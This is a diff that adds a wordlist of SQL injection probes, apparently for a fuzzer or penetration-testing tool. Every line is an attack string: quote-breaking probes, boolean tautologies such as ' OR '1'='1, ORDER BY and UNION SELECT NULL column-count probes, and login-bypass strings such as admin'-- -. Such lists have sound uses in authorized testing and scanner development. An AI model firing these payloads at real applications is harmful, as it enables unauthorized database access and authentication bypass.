@@ -1,0 +1,32 @@
+# Error-based / boolean-based / generic SQLi probes
+'
+"
+''
+""
+' OR '1'='1
+" OR "1"="1
+' OR 1=1-- -
+" OR 1=1-- -
+' OR 1=1#
+' OR 1=1/*
+') OR ('1'='1
+') OR ('1'='1'-- -
+1' ORDER BY 1-- -
+1' ORDER BY 10-- -
+' UNION SELECT NULL-- -
+' UNION SELECT NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL,NULL-- -
+1 AND 1=1
+1 AND 1=2
+' AND '1'='1
+' AND '1'='2
+`
+;
+--
+/*
+' OR 'a'='a
+admin'-- -
+admin' #
+1' AND '1'='1
+1" AND "1"="1
